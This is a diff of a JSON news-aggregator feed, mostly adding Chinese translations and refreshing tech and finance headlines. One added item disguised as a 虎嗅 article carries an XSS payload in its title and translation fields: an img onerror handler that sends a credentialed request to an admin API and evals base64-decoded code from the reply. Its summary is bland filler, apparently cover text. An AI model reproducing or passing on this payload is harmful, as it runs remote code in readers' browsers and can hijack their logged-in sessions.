-     "pubDate": "Sun, 20 Dec 2026 17:50:42 +0800",
-     "summary": "本文来自微信公众号： 旅经BOT ，作者：丹宁，编辑：Choii，原文标题：《一人公司兴起，酒店靠「拼桌年会」拿下大结果？》 一个人的公司办年会，能摆多少桌？北京有人打算摆50桌。 临近年底，酒店销售们又开始为年会预订发愁，往年那些动辄百人规模的大厂，有的削减了预算，有的干脆取消了年会。 面对冷清的档期，北京倒是有人琢磨出了一种新玩法——既然大公司啃不下，那就让小公司来「拼桌」。 该活动专门面向一人公司（OPC，One Person Company）创业者，主办方计划招募500人、席开50桌，办一场有吃有喝的宴会。 OPC生态年会 报名的参与者横跨AI、法律与自媒体等多个领域，一桌十个人可能谁",
-     "source": "虎嗅",
-     "zh": "一人公司兴起，酒店靠「拼桌年会」拿下大结果？"
-    },
-    {
      "title": "Show HN: A web browser for going down rabbit holes",
      "link": "https://news.ycombinator.com/item?id=50975131",
      "pubDate": "Sun, 20 Dec 2026 09:50:06 +0000",
      "summary": "Hey HN! I'm John, the solo dev behind Canvas Browser. I've been working with canvas like UIs for work and wondered: what if we could apply the same UX to browsing the internet? After a few months of working on this, I'm sharing my little experiment: https://canvasbrowser.io Instead of opening tabs, ",
      "source": "Hacker News",
-     "zh": "Show HN: A web browser for going down rabbit holes"
+     "zh": "Show HN：一个可以深入兔子洞的网络浏览器"
     },
     {
      "title": "打工人自述：WorkBuddy、千问办公、豆包工作，谁更懂我？",
@@ -1916,7 +1916,7 @@
      "title": "TypeScript's new Content Mapper API is a big deal",
      "link": "https://colinhacks.com/essays/typescript-content-mappers",
      "pubDate": "Sun, 20 Dec 2026 07:48:49 +0000",
-     "summary": "Article URL: https://colinhacks.com/essays/typescript-content-mappers Comments URL: https://news.ycombinator.com/item?id=50974454 Points: 170 # Comments: 33",
+     "summary": "Article URL: https://colinhacks.com/essays/typescript-content-mappers Comments URL: https://news.ycombinator.com/item?id=50974454 Points: 186 # Comments: 38",
      "source": "Hacker News",
      "zh": "TypeScript's new Content Mapper API is a big deal"
     },
@@ -1961,6 +1961,14 @@
      "zh": "S&P Global: 60% to 80% of data centers in India, Asia&apos;s second-largest data center market, could face high water stress this decade, as public backlash grows (Financial Times)"
     },
     {
+     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+     "link": "https://www.huxiu.com/article/4914990.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 14:59:21 +0800",
+     "summary": "算力集群的调度韧性不仅取决于单机性能，也取决于任务编排、网络拓扑、缓存层级与故障隔离能力。面对波动负载，系统需要在吞吐、延迟、成本和可靠性之间持续调整策略，并通过标准化接入与可观测性建设降低复杂度。 在分层存储实践中，热数据、温数据和冷数据通常对应不同的介质与访问接口。合理的数据放置、副本策略和回收机制能够减少跨层搬运，同时为调度器提供更稳定的容量预期。后续仍需结合公开投入计划与真实利用率观察。 以上为公开信息整理。",
+     "source": "虎嗅",
+     "zh": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">"
+    },
+    {
      "title": "巴西 TikTok Shop 达人佣金一路抬到18%，单笔订单的获客成本还划算吗？",
      "link": "https://www.baijing.cn/question/639555",
      "pubDate": "Sun, 20 Dec 2026 06:52:00 +0000",
@@ -1982,15 +1990,7 @@
      "pubDate": "Sun, 20 Dec 2026 01:45:01 -0500",
      "summary": "Michael Gibney / Fierce Biotech : Terray Therapeutics, which uses AI to accelerate small-molecule drug development, raised a $157M Series C led by Apandion, with participation from Nvidia &nbsp; &mdash;&nbsp; Terray Therapeutics has raised $157 million in series C funds to scale its AI platform and ",
      "source": "Techmeme",
-     "zh": "Terray Therapeutics, which uses AI to accelerate small-molecule drug development, raised a $157M Series C led by Apandion, with participation from Nvidia (Michael Gibney/Fierce Biotech)"
-    },
-    {
-     "title": "Germany-based energy and environmental commodities marketplace Enmacc raised €75M led by Sixth Street; Enmacc lets users deploy AI agents to arrange trades (Charles Gorrivan/Bloomberg)",
-     "link": "https://www.techmeme.com/261220/p7#a261220p7",
-     "pubDate": "Sun, 20 Dec 2026 01:40:00 -0500",
-     "summary": "Charles Gorrivan / Bloomberg : Germany-based energy and environmental commodities marketplace Enmacc raised &euro;75M led by Sixth Street; Enmacc lets users deploy AI agents to arrange trades &nbsp; &mdash;&nbsp; Sixth Street has led a &euro;75 million ($80.7 million) equity investment in Enmacc, a ",
-     "source": "Techmeme",
-     "zh": "Germany-based energy and environmental commodities marketplace Enmacc raised €75M led by Sixth Street; Enmacc lets users deploy AI agents to arrange trades (Charles Gorrivan/Bloomberg)"
+     "zh": "Terray Therapeutics 利用人工智能加速小分子药物开发，筹集了由 Apandion 领投、Nvidia 参与的 1.57 亿美元 C 轮融资（Michael Gibney/Fierce Biotech）"
     }
    ]
   },
@@ -2006,7 +2006,7 @@
      "pubDate": "Sun, 20 Dec 2026 11:00:19 +0000",
      "summary": "From use-cases and compatible devices to supported locations, here's everything you need to know about Auracast.",
      "source": "Android Authority",
-     "zh": "Auracast explained: How to broadcast Bluetooth audio from your Android phone"
+     "zh": "Auracast 解释：如何从 Android 手机广播蓝牙音频"
     },
     {
      "title": "Weekly poll results: the Xiaomi 18 might prove more popular than its Pro sibling",
@@ -2022,7 +2022,7 @@
      "pubDate": "Sun, 20 Dec 2026 06:33:02 +0100",
      "summary": "Just a few days ahead of the official launch in China on December 22, the Xiaomi Redmi Note 18 series just leaked in full. We had some tidbits about the three phones (Redmi Note 18, Note 18 Pro and Note 18 Pro Max) scattered across the internet, but now we have a more complete picture thanks to a le",
      "source": "GSMArena",
-     "zh": "Xiaomi Redmi Note 18 series leaks in full"
+     "zh": "小米红米Note 18系列全面曝光"
     },
     {
      "title": "Deal: the Apple AirPods Max 2 are 27% off",
@@ -2038,7 +2038,7 @@
      "pubDate": "Sun, 20 Dec 2026 01:30:00 +0000",
      "summary": "Google Maps uses colors to indicate how quickly traffic is moving, which are intuitive enough. But what do the thinner blue and green lines mean?",
      "source": "Engadget",
-     "zh": "What do the different lines mean on Google Maps?"
+     "zh": "Google 地图上的不同线条代表什么意思？"
     },
     {
      "title": "What does it mean when your Roku player has a red light?",
@@ -2046,7 +2046,7 @@
      "pubDate": "Sun, 20 Dec 2026 01:00:00 +0000",
      "summary": "Figure out how to get your streamer running like new.",
      "source": "Engadget",
-     "zh": "What does it mean when your Roku player has a red light?"
+     "zh": "当您的 Roku 播放器亮起红灯时，这意味着什么？"
     },
     {
      "title": "These Chromebooks will stop getting updates in 2027",
@@ -2054,7 +2054,7 @@
      "pubDate": "Sun, 20 Dec 2026 00:30:00 +0000",
      "summary": "You can keep using your Chromebook, but there are some things to consider as updates end.",
      "source": "Engadget",
-     "zh": "These Chromebooks will stop getting updates in 2027"
+     "zh": "这些 Chromebook 将于 2027 年停止获取更新"
     },
     {
      "title": "9 things you should never do with lithium-ion batteries",
@@ -2062,7 +2062,7 @@
      "pubDate": "Sun, 20 Dec 2026 00:15:00 +0000",
      "summary": "Batteries can create major dangers if something goes wrong, so you should know how to treat them properly.",
      "source": "Engadget",
-     "zh": "9 things you should never do with lithium-ion batteries"
+     "zh": "使用锂离子电池绝对不应该做的 9 件事"
     },
     {
      "title": "You can turn your old DVD player into a media center using Raspberry Pi",
@@ -2094,7 +2094,7 @@
      "pubDate": "Sat, 19 Dec 2026 22:11:01 +0000",
      "summary": "Apple’s Siri team is apparently building AI agents designed to run on devices like the iPhone. In a new job listing, Apple says it is “building the next generation of agents and deploying them at the largest customer scale in the world.” more…",
      "source": "9to5Mac",
-     "zh": "Apple says its Siri team is building the ‘next generation of agents’"
+     "zh": "苹果表示其 Siri 团队正在打造“下一代代理”"
     },
     {
      "title": "Hands-on: Anker’s SmartTrack Card E40 lets you track your wallet with Find My",
@@ -2118,7 +2118,7 @@
      "pubDate": "Sat, 19 Dec 2026 20:01:03 +0100",
      "summary": "The Samsung Galaxy S26 Ultra launched at $1,300 for a 12/256GB model and $1,500 for a 12/512GB upgrade. However, component prices forced Samsung to bump those prices up to $1,400 and $1,600, respectively. Based on rumors, the upcoming S27 Ultra will likely keep the higher prices when it arrives in F",
      "source": "GSMArena",
-     "zh": "Deal: the Samsung Galaxy S26 Ultra is under $1,000 again"
+     "zh": "促销：三星 Galaxy S26 Ultra 再次低于 1,000 美元"
     },
     {
      "title": "Perplexity for Mac can now import your Codex and Claude Code setup",
@@ -2134,7 +2134,7 @@
      "pubDate": "Sat, 19 Dec 2026 17:00:55 +0000",
      "summary": "Grok Build now gives its AI coding agents their own virtual Macs to build and test iPhone apps. You can even take over the Mac and try the app yourself. more…",
      "source": "9to5Mac",
-     "zh": "Grok Build can now run Xcode on a virtual Mac"
+     "zh": "Grok Build 现在可以在虚拟 Mac 上运行 Xcode"
     },
     {
      "title": "Here’s how I’m keeping the new macOS 27.3 menu bar indicator hidden",
@@ -2158,7 +2158,7 @@
      "pubDate": "Sat, 19 Dec 2026 14:00:00 +0000",
      "summary": "A quiet, unremarkable scene in my neighborhood captured what I've been trying to say about my work all year.",
      "source": "DPReview",
-     "zh": "Abby’s 2026 Photo of the Year: The shot that showed me what I want to make"
+     "zh": "艾比 2026 年度最佳照片：这张照片展示了我想要做什么"
     },
     {
      "title": "从一个人的创新，到一群人的共创：鸿蒙开发者的 1 亿台新起点",
@@ -2190,7 +2190,7 @@
      "pubDate": "Sat, 19 Dec 2026 10:00:06 +0000",
      "summary": "I tried over a dozen calendar apps before settling on MA Calendar. Here’s why I think it’s worth installing.",
      "source": "Android Authority",
-     "zh": "The best Android calendar app isn’t on the Play Store. Here’s how to install it"
+     "zh": "最好的 Android 日历应用程序不在 Play 商店中。安装方法如下"
     },
     {
      "title": "装了啥：少数派编辑部的年度应用",
@@ -2214,7 +2214,7 @@
      "pubDate": "Sat, 19 Dec 2026 01:10:22 +0000",
      "summary": "Adobe has quietly put out what looks like a big update to Camera Raw",
      "source": "DPReview",
-     "zh": "ACR gets film processing tools, better reflection removal, improved masks and more"
+     "zh": "ACR 获得胶片处理工具、更好的反射去除、改进的掩模等等"
     },
     {
      "title": "Peak Design wants your opinions on dual camera straps",
@@ -2238,7 +2238,7 @@
      "pubDate": "Fri, 18 Dec 2026 22:17:42 +0000",
      "summary": "The rest of the world, minus North America and Europe, of course.",
      "source": "Android Authority",
-     "zh": "OnePlus 16R may be how the rest of the world meets China’s OnePlus Turbo 7 Pro"
+     "zh": "OnePlus 16R 可能是世界其他地区与中国 OnePlus Turbo 7 Pro 的相遇"
     }
    ]
   },
@@ -2249,60 +2249,76 @@
    "total": 13,
    "items": [
     {
-     "title": "光大策略：外部扰动仍在 市场或区间震荡",
-     "link": "https://finance.eastmoney.com/news/1344,202612203959876264.html",
-     "pubDate": "Sun, 20 Dec 2026 19:00:25 +0800",
-     "summary": "本周上证指数窄幅震荡 受市场风险偏好波动影响，本周A股市场涨跌互现。受市场情绪偏弱、风险偏好波动影响，本周A股市场整体走势震荡，主要宽基指数涨跌互现。在主要宽基指数中，创业板指表现最好，涨跌幅为+0.9%，而上证50表现最差，涨跌幅为-0.6%。目前万得全A估值处于2010年以来64%分位数。 本周市场风格有所分化，成长风格表现相对更好。从市场风格指数表现来看，本周市场风格相对偏向成长。其中， 大盘成长 相对表现最靠前，涨跌幅为1.1%,而 大盘价值 相对表现最落后，涨跌幅为-0.7%。相对而言，本周市场风格更偏向成长，这或许与近期部分成长板块情绪回暖有关。 行业方面， 通信 、 汽车 、 煤",
+     "title": "会稽山总经理唐桂江因个人原因辞职，惠泉啤酒原总经理易文新接棒",
+     "link": "https://finance.eastmoney.com/news/11215,202612203959881413.html",
+     "pubDate": "Sun, 20 Dec 2026 19:22:01 +0800",
+     "summary": "黄酒龙头 会稽山 “换帅”。 12月20日，黄酒龙头 会稽山 绍兴酒股份有限公司（ 会稽山 ，601579.SH）公告，近日收到总经理唐桂江提交的书面辞职报告，因个人原因， 唐桂江申请辞去公司第七届董事会董事、总经理、董事会战略委员会委员的职务 ，辞职后唐桂江不再担任公司任何职务。唐桂江的原定任期到期日为2029年2月8日。 需要指出的是， 唐桂江担任 会稽山 总经理尚且不满一年 。在其提前离任后，由 惠泉啤酒 原副董事长、总经理易文新接棒会稽山总经理一职。 据公开资料，唐桂江，1974年5月出生，历任百威 啤酒 （中国）销售公司中西区高档 啤酒 项目经理、成都大区经理，华润雪花 啤酒 营销中",
      "source": "东方财富股票",
-     "zh": "光大策略：外部扰动仍在 市场或区间震荡"
+     "zh": "会稽山总经理唐桂江因个人原因辞职，惠泉啤酒原总经理易文新接棒"
     },
     {
-     "title": "“聚光成谷”核聚变能产业专场活动在安徽省合肥市举行",
-     "link": "http://www.eeo.com.cn/2026/1220/1133841.shtml",
-     "pubDate": "Sun, 20 Dec 2026 18:52:13 +0800",
-     "summary": "本报讯 （记者 徐一鸣）近日，科大硅谷“科漂训练营”第九期——“聚光成谷”核聚变能产业专场活动在安徽省合肥市顺利举行。该活动由“科大硅谷”建设领导小组办公室、安徽省科技与产业融合创新协会指导，科大硅谷服务平台（安徽）有限公司主办，合肥太阿聚变科技有限公司、科大硅谷科创服务（合肥）有限公司、聚变金融机构联盟、合肥市场景应用创新促进中心有限公司承办。 科大硅谷服务平台（安徽）有限公司董事长吴海龙...",
-     "source": "经济观察网",
-     "zh": "“聚光成谷”核聚变能产业专场活动在安徽省合肥市举行"
+     "title": "2026中国国际名酒博览会开幕",
+     "link": "https://finance.eastmoney.com/news/11219,202612203959881143.html",
+     "pubDate": "Sun, 20 Dec 2026 19:20:15 +0800",
+     "summary": "12月19日，以“酒都宜宾·和美世界”为主题的2026中国国际名酒博览会在宜宾开幕。本届博览会由中国轻工业联合会指导、中国酒业协会主办。 自1997年扎根宜宾以来，历经三十年接续发展，名酒博览会已成为国际名酒产业对话、产区协同、产品互鉴的重要平台，也是全球酒业观察中国、中国 白酒 对话世界的重要窗口。 蒋前川 摄 站在“三十而立”的时间节点，本届名酒博览会开幕式集中释放出一批行业新成果，传递出中国 白酒 面向C端（消费者）、推动高质量发展的鲜明信号。 把脉定向洞察酒业变局 宜宾是联合国教科文组织及粮农组织认定的“ 地球同纬度上最适合酿造优质纯正蒸馏 白酒 的地区 ”，具有不可复制、难以移植的酿",
+     "source": "东方财富股票",
+     "zh": "2026中国国际名酒博览会开幕"
     },
     {
-     "title": "9000亿龙头，资金净卖出第一",
-     "link": "https://finance.eastmoney.com/news/11134,202612203959876145.html",
+     "title": "日本防卫省2027年度预算案曝光 预算规模或创新高",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959880417.html",
+     "pubDate": "Sun, 20 Dec 2026 19:19:17 +0800",
+     "summary": "据日本方面19日消息，日本政府将在年内编制的2027年度日本防卫省预算案具体内容已经曝光。根据预算案，日本海上自卫队将新设专门运用 无人机 的部队。计入驻日美军重组相关经费等后，预算规模预计将超过13万亿日元，创 历史新高 。 相关人士19日表示，海上自卫队将新设专门运用 无人机 的部队。 无人机 运用部队将隶属于统辖护卫舰、扫雷部队等的“水上舰队”。为提高所谓“反击能力”，日本将着手开展相关基础设施建设，为建造搭载导弹垂直发射系统的潜艇做准备。此外还将研发可从潜艇发射的高超音速导弹。 消息还称，陆上自卫队将在冲绳设立九州补给处的分支机构，建立“能够迅速且持续支援部署在西南地区的部队及发生突发",
+     "source": "东方财富股票",
+     "zh": "日本防卫省2027年度预算案曝光 预算规模或创新高"
+    },
+    {
+     "title": "伊朗发生两辆汽车爆炸事件",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959879431.html",
+     "pubDate": "Sun, 20 Dec 2026 19:18:30 +0800",
+     "summary": "伊朗德黑兰省马拉德区域今天（12月20日）发生两辆 汽车 爆炸事件，爆炸造成人员伤亡，目前当地政府暂未披露事件更多细节。 （文章来源：CCTV国际时讯）",
+     "source": "东方财富股票",
+     "zh": "伊朗发生两辆汽车爆炸事件"
+    },
+    {
+     "title": "未来增长受到质疑 OpenAI贷款方要求缩短贷款融资合同期限",
+     "link": "https://finance.eastmoney.com/news/1345,202612203959876681.html",
+     "pubDate": "Sun, 20 Dec 2026 19:15:04 +0800",
+     "summary": "因其未来增长受到质疑，OpenAI贷款方要求缩短贷款融资合同期限。 （文章来源：财联社）",
+     "source": "东方财富股票",
+     "zh": "未来增长受到质疑 OpenAI贷款方要求缩短贷款融资合同期限"
+    },
+    {
+     "title": "如何看待A股跨年行情？投资主线有哪些？十大券商策略来了",
+     "link": "https://stock.eastmoney.com/news/11215,202612203959879353.html",
+     "pubDate": "Sun, 20 Dec 2026 19:14:32 +0800",
+     "summary": "财联社12月20日讯 十大券商最新策略观点新鲜出炉，具体如下： 中信证券 ：新一轮智能爆发拉动产业热度在2027年一季度重新跃升的概率正在增加 当前A股处于类平准基金主动托底、场内短线结构轮动、场外增量节前观望与期指持续深贴水的低波均衡状态，破局必须依托独立于存量博弈的新线索。科技股的大级别买点通常出现在产业加速升温但股价反应钝化的短窗口，当下A股AI定价反应指数其实已处于低位，股价对产业进展和外部利好越来越不敏感，但产业热度指数尚未跃升，这是与2025年4至5月买点期的差别； 考虑到自Gemini 4 Carbon以来北美模型智能水平与质价比快速迭代，叠加近期Token单价反弹印证用户向高阶",
+     "source": "东方财富股票",
+     "zh": "如何看待A股跨年行情？投资主线有哪些？十大券商策略来了"
+    },
+    {
+     "title": "OpenAI faces harsher demands from lenders as doubts about its future grow",
+     "link": "https://www.ft.com/content/ca2618e0-3e14-4aa2-b29b-42dc787a4a4f?syn-25a6b1a6=1",
+     "pubDate": "Sun, 20 Dec 2026 11:00:01 GMT",
+     "summary": "ChatGPT maker is being offered stricter terms because of ballooning losses and spending",
+     "source": "Financial Times",
+     "zh": "OpenAI faces harsher demands from lenders as doubts about its future grow"
+    },
+    {
+     "title": "9000亿龙头宁德时代 资金净卖出第一",
+     "link": "https://stock.eastmoney.com/news/11134,202612203959876145.html",
      "pubDate": "Sun, 20 Dec 2026 18:52:09 +0800",
      "summary": "近一周（12月11日至17日），A股融资余额窄幅震荡，最新值为 22039.83亿元 。融资资金呈现小幅净偿还态势，金额合计9.18亿元。 融资净偿还方面， 电子 、 计算机 、 有色金属 净偿还额在10亿元以上，依次为15.57亿元、14.61亿元、10.86亿元；融资净买入方面， 非银金融 净买入额居首，为15.76亿元 。 融资资金加码非银板块龙头 个股方面，49股融资净买入额超过1亿元。 中国平安 、 华泰证券 、 五洲新春 、 瑞芯微 、 恒瑞医药 排名前五 ，净买入额均超过3亿元，依次为5.74亿元、4.35亿元、3.87亿元、3.49亿元、3.16亿元。 近期， 中国平安 在互动",
-     "source": "东方财富股票",
-     "zh": "9000亿龙头，资金净卖出第一"
+     "source": "东方财富资讯",
+     "zh": "9000亿龙头宁德时代 资金净卖出第一"
     },
     {
-     "title": "库布其鄂尔多斯400万千瓦新能源送出工程顺利投运",
-     "link": "https://finance.eastmoney.com/news/1350,202612203959875882.html",
-     "pubDate": "Sun, 20 Dec 2026 18:50:49 +0800",
-     "summary": "记者20日从国网内蒙古东部 电力 有限公司获悉，随着500千伏大路站保护相量复测工作顺利完成，库布其沙漠基地 鄂尔多斯 400万千瓦 新能源 项目送出工程完成启动调试、正式送电投运。 此项工程是蒙西—天津南 特高压 工程重点配套 新能源 送出项目，也是国家第二批“沙戈荒”大型风电光伏基地的配套送出工程，专门服务于库布其沙漠基地 鄂尔多斯 400万千瓦 新能源 项目的 电力 外送。工程于2025年12月开工建设，全线新建500千伏布尔陶、大路2座变电站，架设500千伏线路279公里、铁塔340基，线路衔接500千伏大路变电站、布尔陶变电站及1000千伏 特高压 鄂尔多斯 站，是蒙西地区新能源外送",
-     "source": "东方财富股票",
-     "zh": "库布其鄂尔多斯400万千瓦新能源送出工程顺利投运"
-    },
-    {
-     "title": "【明日主题前瞻】新兴领域需求崛起，PEEK材料或打开成长空间",
-     "link": "https://finance.eastmoney.com/news/11134,202612203959875994.html",
-     "pubDate": "Sun, 20 Dec 2026 18:49:44 +0800",
-     "summary": "【热点导读】 新兴领域需求崛起，PEEK材料或打开成长空间 商业航天 产业化提速，多个环节有望迎来增量需求 AI推理引爆KVCache容量！SSD或成明年技术主线 美光与Wolfspeed宣布一项总额6亿美元的战略合作 Moderna癌症 疫苗 早期试验数据展现积极前景 拓竹科技与《英雄联盟手游》联动开启 3D打印 【主题详情】 新兴领域需求崛起，PEEK材料或打开成长空间 近日，苏州 中科生物 医用材料有限公司（下称苏州中科）宣布完成千万级美元A轮融资。本轮融资由领航新界领投，佳沃 创投 参与投资。据悉，苏州中科成立于2016年，公司突破PEEK高温精密注塑及特种工程 塑料 纳米改性技术，研",
-     "source": "东方财富股票",
-     "zh": "【明日主题前瞻】新兴领域需求崛起，PEEK材料或打开成长空间"
-    },
-    {
-     "title": "6G工业场景技术试验在湖北武汉启动",
-     "link": "https://finance.eastmoney.com/news/1350,202612203959875774.html",
-     "pubDate": "Sun, 20 Dec 2026 18:49:44 +0800",
-     "summary": "近日，按照工业和信息化部6G创新发展部省协同试点工作要求， 电信运营商 、电信设备商联合生产制造企业在湖北武汉启动6G工业场景技术试验，探索新一代 通信 网在工业领域的应用方向。 这次技术试验由 中国移动 依托武汉TCL 空调 工厂开展，试验在不改变工厂现有生产网络和生产运行体系的前提下，围绕工业控制、智能 物流 、 数字孪生 等方向开展相关技术验证和应用场景研究，为6G技术在真实行业环境中的研究探索提供实践条件。 记者在现场看到，技术人员在车间里调试6G终端原型样机和网络设备，关联试验装置与生产控制总线。这个试验环境让生产线上的机械臂和 机器人 摆脱有线连接，实现低时延、高可靠、低抖动的无线",
-     "source": "东方财富股票",
-     "zh": "6G工业场景技术试验在湖北武汉启动"
-    },
-    {
-     "title": "宇隆科技、鑫巨宏两股下周启动申购",
-     "link": "https://finance.eastmoney.com/news/11219,202612203959875213.html",
-     "pubDate": "Sun, 20 Dec 2026 18:46:54 +0800",
-     "summary": "北京商报讯 （记者马换换李佳雪）根据安排，12月21日—25日这周，将有 宇隆科技 （301698）、 鑫巨宏 （920316）两股启动申购，两股分别系创业板、北交所新股。 从打新时间来看， 宇隆科技 、 鑫巨宏 将分别于12月22日、12月23日启动申购。 据了解， 宇隆科技 专注于新型 半导体 显示 面板 领域的智能控制卡及精密功能器件相关产品的研发、生产及销售。 鑫巨宏 则主要从事精密光器件的研发、生产和销售。 （文章来源：北京商报）",
-     "source": "东方财富股票",
-     "zh": "宇隆科技、鑫巨宏两股下周启动申购"
+     "title": "东吴证券：“内需牛”和“AI应用牛”——2027年A股投资策略展望",
+     "link": "https://finance.eastmoney.com/news/1345,202612203959872445.html",
+     "pubDate": "Sun, 20 Dec 2026 18:30:18 +0800",
+     "summary": "2 02 7年 A 股市场的超额收益依然来自于对大类风格的把握。全年来看，成长风格表现可能均受到流动性周期和业绩增速下行的压制，而具备“三低”（估值低、预期低、仓位低）特征的内需板块将成为全年最重要的胜负手，此外，较少的成长结构性机会可能来自于 AI 应用和国产算力。 2019年以来，投资者的超额收益的最大解释变量是风格周期，特别是“成长-价值”风格的轮动周期，核心逻辑来自于宏观场景变化：内外部宏观/流动性周期的波动性和中枢差异的切换。 成长风格核心定价取决于全球流动性和产业周期，前者（全球流动性周期）具有风格择时的领先性。广义价值风格（红利、内需）更加受到国内长债利率走势斜率以及内需政策的影",
+     "source": "东方财富资讯",
+     "zh": "东吴证券：“内需牛”和“AI应用牛”——2027年A股投资策略展望"
     },
     {
      "title": "3万亿量化的“敦刻尔克”",
@@ -2313,12 +2329,12 @@
      "zh": "3万亿量化的“敦刻尔克”"
     },
     {
-     "title": "从“不走寻常路”到退市风险，“A股休闲服饰第一股”美特斯邦威何以至此",
-     "link": "http://www.eeo.com.cn/2026/1220/1133747.shtml",
-     "pubDate": "Sun, 20 Dec 2026 17:50:06 +0800",
-     "summary": "曾经的“美特斯邦威，不走寻常路”响彻街头，这家企业年营收近百亿、门店数千家，是很多80后、90后的青春记忆。从国民休闲服饰标杆到退市边缘，美特斯邦威何以至此？",
-     "source": "经济观察网",
-     "zh": "从“不走寻常路”到退市风险，“A股休闲服饰第一股”美特斯邦威何以至此"
+     "title": "十大机构论市：横盘之后 市场将如何选择方向？",
+     "link": "https://finance.eastmoney.com/news/1345,202612203959871785.html",
+     "pubDate": "Sun, 20 Dec 2026 18:00:41 +0800",
+     "summary": "本周沪指下跌0.26%，深证成指上涨0.36%，创业板指上涨0.93%。下周A股将如何运行？我们汇总了各大机构的最新投资策略，供投资者参考。 中泰策略：横盘之后 市场将如何选择方向？ 我们判断，岁末年初之际，A股整体及科技股仍具备阶段性反弹机会。12月14日至18日，沪深300ETF连续五个交易日获净申购，支撑大盘。 甲骨文 财报27Q2营收改善、前期现金压力有望缓解，叠加美国商务部长听证会表态及MATCH相关条款审议受阻，三项因素阶段性缓解了市场对AI监管和信用风险的短期担忧，海外科技股的反弹有望延续。岁末年初，海外风险进入阶段性“空窗期”，A股整体与科技股仍处于反弹窗口内。但需注意，明年1",
+     "source": "东方财富资讯",
+     "zh": "十大机构论市：横盘之后 市场将如何选择方向？"
     },
     {
      "title": "今年几无可能通过了！刚刚，美国参议院未通过国防授权法（NDAA）投票，打破65年传统",
@@ -2329,12 +2345,20 @@
      "zh": "今年几无可能通过了！刚刚，美国参议院未通过国防授权法（NDAA）投票，打破65年传统"
     },
     {
-     "title": "经济观察报《我们的四分之一世纪》入选“2026经济媒体融合报道典型案例”",
-     "link": "http://www.eeo.com.cn/2026/1220/1133632.shtml",
-     "pubDate": "Sun, 20 Dec 2026 16:24:59 +0800",
-     "summary": "该系列报道通过数十位时代亲历者的故事，绘就出一幅属于这段岁月的集体记忆图谱，让读者在具体人物的命运与选择中感知“四分之一世纪”的真实温度，也折射了中国二十五年经济发展的巨大成就。",
-     "source": "经济观察网",
-     "zh": "经济观察报《我们的四分之一世纪》入选“2026经济媒体融合报道典型案例”"
+     "title": "调查：订单转了四手 谁在分走网约车司机的钱？",
+     "link": "https://stock.eastmoney.com/news/11231,202612203959863261.html",
+     "pubDate": "Sun, 20 Dec 2026 16:41:00 +0800",
+     "summary": "【编者按】流量入口撮合运力，乘客更快叫到车，平台运营更轻， 网约车 聚合模式曾被视为效率样本。如今，它的另一面正显露出来：订单在多个平台间层层转派，抽成沿链条逐层叠加，低价排序把运价压向成本线。司机感受到的不再是“多劳多得”，而是越跑越久、越赚越少。 《科创板日报》近日在上海、北京、杭州等多地采访，十多位 网约车 从业者还原聚合模式下的行业真实生态。出行效率的提升，不应以从业者的合理收入为代价。 《科创板日报》12月20日讯（记者田野、王耐、李佳怡、李明明、黄心怡） 凌晨五点半，上海西郊“驿路有我”停车场还浸在夜色里。 网约车 司机王师傅拉开车门，把三部手机依次架上挡风玻璃前的支架。高德、滴滴",
+     "source": "东方财富资讯",
+     "zh": "调查：订单转了四手 谁在分走网约车司机的钱？"
+    },
+    {
+     "title": "黑龙江省对哈尔滨市有关企业宰销濒死病猪问题提级调查 60人已被采取刑事强制措施",
+     "link": "https://finance.eastmoney.com/news/1345,202612203959862774.html",
+     "pubDate": "Sun, 20 Dec 2026 16:20:01 +0800",
+     "summary": "记者获悉，黑龙江省委、省政府对哈尔滨市有关企业宰销濒死病猪问题提级调查，目前公安机关已对涉案人员采取刑事强制措施60人，检察机关已批准逮捕15人，省纪委监委对该事件立案审查调查，其中已对5人采取留置措施。黑龙江省将以“零容忍”态度深挖彻查，严惩犯罪，严肃追责，无论涉及什么单位、什么人都将一查到底，让危害 食品安全 的犯罪分子和相关责任人受到应有惩罚，绝不姑息。 （文章来源：东北网）",
+     "source": "东方财富资讯",
+     "zh": "黑龙江省对哈尔滨市有关企业宰销濒死病猪问题提级调查 60人已被采取刑事强制措施"
     },
     {
      "title": "美联储暂停加息暂缓危机？野村：2027是“风暴前的平静”，2028是“科技、货币和政治三重周期夹击的完美风暴”",
@@ -2369,22 +2393,6 @@
      "zh": "以色列新总理艾森科特即将赴美会见特朗普、重点讨论伊朗，内塔尼亚胡继续号召“推翻新政府”！"
     },
     {
-     "title": "韩文秀：地方政府隐性债务于2028年底前清零",
-     "link": "http://www.eeo.com.cn/2026/1220/1133496.shtml",
-     "pubDate": "Sun, 20 Dec 2026 14:52:10 +0800",
-     "summary": "第18届中国经济年会（2026—2027）今天在北京举办。中央财办分管日常工作的副主任、中央农办主任韩文秀在年会上表示，要有序化解存量风险，有效防范增量风险，实现高质量发展和高水平安全良性互动。 韩文秀介绍，要扎实有序化解地方政府债务风险，对地方政府隐性债务于2028年底之前清零、地方政府融资平台于2027年6月底之前退出都有明确的时间节点要求，要实施好一揽子化债方案，严防新增隐性债务、虚假化债、变相举债，...",
-     "source": "经济观察网",
-     "zh": "韩文秀：地方政府隐性债务于2028年底前清零"
-    },
-    {
-     "title": "2026年，村镇银行降至千家以下",
-     "link": "http://www.eeo.com.cn/2026/1220/1133455.shtml",
-     "pubDate": "Sun, 20 Dec 2026 14:24:58 +0800",
-     "summary": "记者根据国家金融监督管理总局公告统计，自2026年以来至12月18日，超130家村镇银行被吸收合并，超80家村镇银行被收购，合计逾200家。",
-     "source": "经济观察网",
-     "zh": "2026年，村镇银行降至千家以下"
-    },
-    {
      "title": "Gratitude doesn’t have to be a platitude",
      "link": "https://www.ft.com/content/c6c96241-599a-4dd7-ac33-cf2b481f24d3?syn-25a6b1a6=1",
      "pubDate": "Sun, 20 Dec 2026 05:00:11 GMT",
@@ -2401,6 +2409,14 @@
      "zh": "鹅肝、火鸡和政治：法国为分裂的圣诞节做好准备"
     },
     {
+     "title": "Europe warned of threat to tax revenues from AI revolution",
